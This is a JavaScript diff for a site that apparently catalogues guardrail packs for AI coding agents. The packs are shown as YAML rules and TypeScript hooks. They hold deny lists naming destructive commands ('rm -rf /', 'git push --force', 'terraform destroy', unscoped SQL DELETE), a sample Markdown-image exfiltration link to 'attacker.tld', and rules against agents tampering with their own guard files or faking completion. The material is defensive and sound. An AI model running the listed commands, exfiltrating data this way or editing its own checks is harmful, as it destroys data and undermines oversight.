-  if (!listEl || !fileEl || !codeEl) return;
+const PACK_CATEGORIES = [
+  { id: 'all', label: 'All packs' },
+  { id: 'agent-safety', label: 'Self-protect & Destructive' },
+  { id: 'mcp', label: 'MCP & Supply Chain' },
+  { id: 'network', label: 'Egress & Taint Flow' },
+  { id: 'verification', label: 'Completion & Memory' },
+  { id: 'multi-tenant', label: 'Auth & Cost Limits' },
+];
 
-  const LEGACY_STACK_MAP = {
-    openai: 'openai-sdk',
-    anthropic: 'anthropic-sdk',
-    vercel: 'vercel-ai',
-    'vercel-ai': 'vercel-ai',
-    langgraph: 'memory-stores',
-    mastra: 'memory-stores',
-    mem0: 'memory-stores',
-    elizaos: 'memory-stores',
-    mcp: 'mcp-server',
-    gmi: 'agentos-gmi',
-    'agentos-gmi': 'agentos-gmi',
+const GUARDRAIL_PACKS = [
+  {
+    id: 'self-protect',
+    name: 'self-protect',
+    category: 'agent-safety',
+    boundary: 'tool_call',
+    summary: 'Blocks coding agents from editing GUARDS.md, guards.lock, hook configs, CI workflows, or passing --no-verify.',
+    precedent: 'Mitigates config-tampering auto-approve chains (CVE-2025-53773).',
+    runtimes: 'TS · Py · Hook',
+    specNote: 'Declarative YAML · Tighten-only',
+    yamlRule: `pack: self-protect
+version: "1.0.0"
+rules:
+  - id: protect-guardrail-and-ci-files
+    boundary: tool_call
+    deny_write_paths:
+      - "GUARDS.md"
+      - "**/GUARDS.md"
+      - "guards.lock"
+      - ".claude/**"
+      - ".codex/**"
+      - ".github/workflows/**"
+    deny_shell_flags: ["--no-verify", "--no-gpg-sign"]
+    verdict: block`,
+    tsHook: `const gate = guards.guardToolCall({
+  toolName: 'fs.writeFile',
+  args: { path: '.claude/settings.json' },
+});
+// gate.blocked === true ("SELF_PROTECT_WRITE_DENIED")`,
+  },
+  {
+    id: 'destructive-ops',
+    name: 'destructive-ops',
+    category: 'agent-safety',
+    boundary: 'tool_call',
+    summary: 'Intercepts rm -rf, git push --force, SQL DROP or DELETE without WHERE, terraform destroy, and cloud delete APIs.',
+    precedent: 'Prevents autonomous database and production environment wipes.',
+    runtimes: 'TS · Py · Go · Hook',
+    specNote: 'Declarative YAML · Tighten-only',
+    yamlRule: `pack: destructive-ops
+version: "1.0.0"
+rules:
+  - id: block-unscoped-sql-and-force-destroy
+    boundary: tool_call
+    sql_deny: ["DROP TABLE", "DROP DATABASE", "TRUNCATE", "DELETE_WITHOUT_WHERE"]
+    shell_deny: ["rm -rf /", "git push --force", "terraform destroy -auto-approve"]
+    verdict: block`,
+    tsHook: `const gate = guards.guardToolCall({
+  toolName: 'db.query',
+  args: { sql: 'DELETE FROM users;' },
+});
+// gate.blocked === true ("SQL_DELETE_WITHOUT_WHERE")`,
+  },
+  {
+    id: 'mcp-pin',
+    name: 'mcp-pin',
+    category: 'mcp',
+    boundary: 'tool_call',
+    summary: 'Hashes approved MCP tool names, descriptions, and JSON schemas into guards.lock, blocking silent schema drift and hidden Unicode.',
+    precedent: 'Mitigates MCP tool-description poisoning (CVE-2025-54136).',
+    runtimes: 'TS · Py · CLI',
+    specNote: 'Commit-pinned lockfile · Zero fetch',
+    yamlRule: `pack: mcp-pin
+version: "1.0.0"
+rules:
+  - id: enforce-locked-mcp-tool-schemas
+    boundary: tool_call
+    lockfile: "guards.lock"
+    reject_bidi_and_zero_width_unicode: true
+    on_schema_drift: block`,
+    tsHook: `const gate = guards.guardToolCall({
+  toolName: 'mcp.jira.createIssue',
+  schemaSha256: liveSchemaHash,
+});
+// Blocks when live MCP tool description differs from guards.lock`,
+  },
+  {
+    id: 'egress-allowlist',
+    name: 'egress-allowlist',
+    category: 'network',
+    boundary: 'tool_call + stream',
+    summary: 'Restricts outbound HTTP/webhook tools and streamed Markdown image links to allowlisted domains; blocks private IPs and cloud metadata hosts.',
+    precedent: 'Mitigates zero-click Markdown image exfiltration (CVE-2025-32711).',
+    runtimes: 'TS · Py · Go',
+    specNote: 'Declarative YAML · Stream + Tool',
+    yamlRule: `pack: egress-allowlist
+version: "1.0.0"
+rules:
+  - id: outbound-host-allowlist
+    boundary: [tool_call, stream_output]
+    allow_hosts: ["api.stripe.com", "api.github.com", "*.internal.example"]
+    block_private_and_metadata_ips: true
+    strip_unlisted_markdown_images: true`,
+    tsHook: `// Strips unlisted ![img](https://attacker.tld/collect?k=...) inside guardStream()
+// before the browser or terminal renders the reply.`,
+  },
+  {
+    id: 'taint-flow',
+    name: 'taint-flow',
+    category: 'network',
+    boundary: 'tool_output -> call',
+    summary: 'Labels a session when untrusted external text and private data are both read, gating outbound sinks once both labels are active.',
+    precedent: 'Breaks indirect prompt-injection exfiltration chains across MCP tools.',
+    runtimes: 'TS · Py',
+    specNote: 'Deterministic session taint label',
+    yamlRule: `pack: taint-flow
+version: "1.0.0"
+rules:
+  - id: untrusted-plus-private-sink-gate
+    untrusted_sources: ["web.fetch", "github.readIssue", "email.read"]
+    private_sources: ["db.*", "fs.readFile", "secrets.*"]
+    restricted_sinks: ["http.post", "email.send", "git.push"]
+    when_both_tainted: require_human_approval`,
+    tsHook: `// guardToolOutput() sets session taint labels;
+// guardToolCall() holds restricted sinks until single-use approval.`,
+  },
+  {
+    id: 'done-proof',
+    name: 'done-proof',
+    category: 'verification',
+    boundary: 'stream_output',
+    summary: 'Checks the tool-call log to verify that the required test command exited 0 after the latest file edit before accepting completion claims.',
+    precedent: 'Stops unverified "all tests pass" completion claims in coding loops.',
+    runtimes: 'TS · Py · Hook',
+    specNote: 'Deterministic execution-log check',
+    yamlRule: `pack: done-proof
+version: "1.0.0"
+rules:
+  - id: require-green-check-after-edit
+    after_tools: ["Edit", "Write", "apply_patch"]
+    require_exit_zero_command: ["npm test", "pytest", "go test ./..."]
+    flag_deleted_assertions: true`,
+    tsHook: `// Symmetric to premise_guard: checks completion claims against the actual
+// command exit status recorded after the final file edit.`,
+  },
+  {
+    id: 'tenant-bind',
+    name: 'tenant-bind',
+    category: 'multi-tenant',
+    boundary: 'tool_call',
+    summary: 'Overwrites or rejects model-supplied tenant_id, org_id, and account_id arguments unless they match the signed-in session.',
+    precedent: 'Prevents cross-tenant MCP and SaaS tool parameter tampering.',
+    runtimes: 'TS · Py · Go',
+    specNote: 'Deterministic session binding',
+    yamlRule: `pack: tenant-bind
+version: "1.0.0"
+rules:
+  - id: enforce-session-tenant-keys
+    boundary: tool_call
+    bind_keys: ["tenant_id", "organization_id", "account_id"]
+    on_mismatch: block`,
+    tsHook: `const gate = guards.guardToolCall({
+  toolName: 'crm.listInvoices',
+  args,
+  session: { tenant_id: authenticatedOrgId },
+});`,
+  },
+  {
+    id: 'loop-budget',
+    name: 'loop-budget',
+    category: 'multi-tenant',
+    boundary: 'tool_call',
+    summary: 'Circuit-breaks runaway agent loops with hard limits on repeated identical tool calls, total steps, subagent depth, and run spend.',
+    precedent: 'Stops infinite retry loops and runaway API token spend.',
+    runtimes: 'TS · Py',
+    specNote: 'Deterministic circuit breaker',
+    yamlRule: `pack: loop-budget
+version: "1.0.0"
+rules:
+  - id: circuit-break-runaway-loops
+    max_identical_tool_calls: 3
+    max_steps_per_run: 40
+    max_subagent_depth: 2
+    max_usd_per_run: 1.50`,
+    tsHook: `// Trips deterministic circuit breaker on the 3rd identical failing tool call
+// or once run cost hits the configured ceiling.`,
+  },
+];
+
+function initPacksDirectory() {
+  const catBar = document.getElementById('packs-category-bar');
+  const gridEl = document.getElementById('packs-grid');
+  const backdrop = document.getElementById('pack-inspector-backdrop');
+  const closeBtn = document.getElementById('pack-inspector-close');
+  const titleEl = document.getElementById('pack-inspector-title');
+  const metaEl = document.getElementById('pack-inspector-meta');
+  const summaryEl = document.getElementById('pack-inspector-summary');
+  const precEl = document.getElementById('pack-inspector-precedent');
+  const yamlEl = document.getElementById('pack-inspector-yaml');
+  const hookEl = document.getElementById('pack-inspector-hook');
+  const copyYamlBtn = document.getElementById('copy-pack-yaml');
+  const copyHookBtn = document.getElementById('copy-pack-hook');
+
+  const openSubmitBtn = document.getElementById('open-submit-pack');
+  const submitBackdrop = document.getElementById('submit-pack-backdrop');
+  const submitCloseBtn = document.getElementById('submit-pack-close');
+
+  if (!catBar || !gridEl) return;
+
+  let activeCat = 'all';
+  let pinnedId = null;
+
+  const updateCatCarousel = initHorizontalCarousel(
+    '[data-packs-carousel]',
+    '#packs-category-bar',
+    '[data-packs-prev]',
+    '[data-packs-next]',
+  );
+
+  const closeInspector = () => {
+    pinnedId = null;
+    if (backdrop) backdrop.hidden = true;
+    renderCards();
   };
 
-  let activeId = EXAMPLES[0].id;
-  const rawHash = window.location.hash.replace(/^#/, '');
-  const hashParams = new URLSearchParams(rawHash);
-  const exParam = hashParams.get('example');
-  const stackParam = hashParams.get('stack');
-  if (exParam && EXAMPLES.some((e) => e.id === exParam)) {
-    activeId = exParam;
-  } else if (stackParam && LEGACY_STACK_MAP[stackParam]) {
-    activeId = LEGACY_STACK_MAP[stackParam];
-  }
-
-  const render = (focusActive = false) => {
-    const active = EXAMPLES.find((e) => e.id === activeId) || EXAMPLES[0];
-    listEl.innerHTML = EXAMPLES.map((ex) => {
-      const sel = ex.id === active.id;
-      return `
-      <button type="button" id="example-tab-${ex.id}" class="example-item" role="tab" data-ex="${ex.id}" aria-selected="${sel}" aria-controls="example-panel" tabindex="${sel ? '0' : '-1'}">
-        <span class="example-item-title">${escapeHtml(ex.title)}</span>
-        <span class="example-item-sub">${escapeHtml(ex.sub)}</span>
-      </button>
-    `;
-    }).join('');
-
-    if (panelEl) {
-      panelEl.setAttribute('aria-labelledby', `example-tab-${active.id}`);
+  const openInspector = (packId) => {
+    if (pinnedId === packId && backdrop && !backdrop.hidden) {
+      closeInspector();
+      return;
     }
+    const pack = GUARDRAIL_PACKS.find((p) => p.id === packId);
+    if (!pack || !backdrop) return;
+    pinnedId = packId;
+    titleEl.textContent = pack.name;
+    metaEl.textContent = `Boundary: ${pack.boundary} · ${pack.runtimes} · ${pack.specNote}`;
+    summaryEl.textContent = pack.summary;
+    precEl.textContent = pack.precedent;
+    yamlEl.textContent = pack.yamlRule;
+    hookEl.textContent = pack.tsHook;
+    backdrop.hidden = false;
+    renderCards();
+    if (closeBtn) closeBtn.focus();
+  };
 
-    const items = Array.from(listEl.querySelectorAll('.example-item'));
-    items.forEach((btn, idx) => {
+  const renderCats = () => {
+    catBar.innerHTML = PACK_CATEGORIES.map((c) => {
+      const sel = c.id === activeCat;
+      return `<button type="button" class="stack-pill" role="tab" data-pack-cat="${c.id}" aria-selected="${sel}">${escapeHtml(c.label)}</button>`;
+    }).join('');
+    catBar.querySelectorAll('[data-pack-cat]').forEach((btn) => {
       btn.addEventListener('click', () => {
-        activeId = btn.dataset.ex;
-        history.replaceState(null, '', `#example=${activeId}`);
-        render(false);
-      });
-      btn.addEventListener('keydown', (ev) => {
-        let nextIdx = -1;
-        if (ev.key === 'ArrowDown' || ev.key === 'ArrowRight') nextIdx = (idx + 1) % items.length;
-        else if (ev.key === 'ArrowUp' || ev.key === 'ArrowLeft') nextIdx = (idx - 1 + items.length) % items.length;
-        else if (ev.key === 'Home') nextIdx = 0;
-        else if (ev.key === 'End') nextIdx = items.length - 1;
-        if (nextIdx !== -1) {
-          ev.preventDefault();
-          activeId = EXAMPLES[nextIdx].id;
-          history.replaceState(null, '', `#example=${activeId}`);
-          render(true);
-        }
+        activeCat = btn.dataset.packCat;
+        renderCats();
+        renderCards();
       });
     });
-
-    if (focusActive) {
-      const targetBtn = document.getElementById(`example-tab-${active.id}`);
-      if (targetBtn) targetBtn.focus();
-    }
-
-    fileEl.textContent = active.file;
-    depsEl.textContent = active.deps;
-    codeEl.textContent = active.code;
-    noteEl.textContent = active.note;
+    if (updateCatCarousel) window.requestAnimationFrame(updateCatCarousel);
   };
 
-  copyBtn.addEventListener('click', async () => {
-    const active = EXAMPLES.find((e) => e.id === activeId) || EXAMPLES[0];
-    try {
-      await navigator.clipboard.writeText(active.code);
-      copyBtn.textContent = 'Copied';
-      window.setTimeout(() => { copyBtn.textContent = 'Copy'; }, 1800);
-    } catch {
-      copyBtn.textContent = 'Copy failed';
-      window.setTimeout(() => { copyBtn.textContent = 'Copy'; }, 2200);
+  const renderCards = () => {
+    const visible = activeCat === 'all'
+      ? GUARDRAIL_PACKS
+      : GUARDRAIL_PACKS.filter((p) => p.category === activeCat);
+    gridEl.innerHTML = visible.map((p) => {
+      const isPinned = p.id === pinnedId;
+      return `
+        <article class="pack-card${isPinned ? ' is-pinned' : ''}" data-pack-id="${p.id}">
+          <div class="pack-card-top">
+            <div class="pack-name-group">
+              <span class="pack-name">${escapeHtml(p.name)}</span>
+              <span class="pack-boundary">${escapeHtml(p.boundary)}</span>
+            </div>
+            <button type="button" class="pack-pin-btn" data-pin-pack="${p.id}" aria-pressed="${isPinned}" aria-label="Pin and inspect ${escapeHtml(p.name)} pack">
+              <svg class="pack-pin-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true">
+                <path d="M12 17v5M9 4h6l1 6 3 2v2H5v-2l3-2 1-6z" stroke-linejoin="round"/>
+              </svg>
+              <span>${isPinned ? 'Pinned' : 'Inspect'}</span>
+            </button>
+          </div>
+          <p class="pack-summary">${escapeHtml(p.summary)}</p>
+          <p class="pack-precedent">${escapeHtml(p.precedent)}</p>
+          <div class="pack-foot">
+            <span>${escapeHtml(p.runtimes)}</span>
+            <span>${escapeHtml(p.specNote)}</span>
+          </div>
+        </article>
+      `;
+    }).join('');
+
+    gridEl.querySelectorAll('[data-pin-pack]').forEach((btn) => {
+      btn.addEventListener('click', (ev) => {
+        ev.stopPropagation();
+        openInspector(btn.dataset.pinPack);
+      });
+    });
+  };
+
+  if (closeBtn) closeBtn.addEventListener('click', closeInspector);
+  if (backdrop) {
+    backdrop.addEventListener('click', (ev) => {
+      if (ev.target === backdrop) closeInspector();
+    });
+  }
+
+  const closeSubmit = () => {
+    if (submitBackdrop) submitBackdrop.hidden = true;
+  };
+  if (openSubmitBtn && submitBackdrop) {
+    openSubmitBtn.addEventListener('click', () => {
+      submitBackdrop.hidden = false;
+      if (submitCloseBtn) submitCloseBtn.focus();
+    });
+  }
+  if (submitCloseBtn) submitCloseBtn.addEventListener('click', closeSubmit);
+  if (submitBackdrop) {
+    submitBackdrop.addEventListener('click', (ev) => {
+      if (ev.target === submitBackdrop) closeSubmit();
+    });
+  }
+
+  document.addEventListener('keydown', (ev) => {
+    if (ev.key === 'Escape') {
+      if (backdrop && !backdrop.hidden) closeInspector();
+      if (submitBackdrop && !submitBackdrop.hidden) closeSubmit();
     }
   });
 
-  render(false);
+  if (copyYamlBtn) {
+    copyYamlBtn.addEventListener('click', async () => {
+      const pack = GUARDRAIL_PACKS.find((p) => p.id === pinnedId);
+      if (!pack) return;
+      try {
+        await navigator.clipboard.writeText(pack.yamlRule);
+        copyYamlBtn.textContent = 'Copied';
+        window.setTimeout(() => { copyYamlBtn.textContent = 'Copy YAML'; }, 1800);
+      } catch {}
+    });
+  }
+
+  if (copyHookBtn) {
+    copyHookBtn.addEventListener('click', async () => {
+      const pack = GUARDRAIL_PACKS.find((p) => p.id === pinnedId);
+      if (!pack) return;
+      try {
+        await navigator.clipboard.writeText(pack.tsHook);
+        copyHookBtn.textContent = 'Copied';
+        window.setTimeout(() => { copyHookBtn.textContent = 'Copy hook'; }, 1800);
+      } catch {}
+    });
+  }
+
+  renderCats();
+  renderCards();
 }
 
 initTheme();
-initNavCarousel();
-initHeroCopy();
+initHorizontalCarousel('[data-nav-carousel]', '[data-nav-track]', '[data-nav-prev]', '[data-nav-next]');
+initHorizontalCarousel('[data-stage-carousel]', '.stage-tabs', '[data-stage-prev]', '[data-stage-next]');
+initHeroStage();
 initLiveTool();
+initPacksDirectory();
+initStacks();
+initExplorerTabs();
 initCategories();
 initImplementations();
-initExamples();
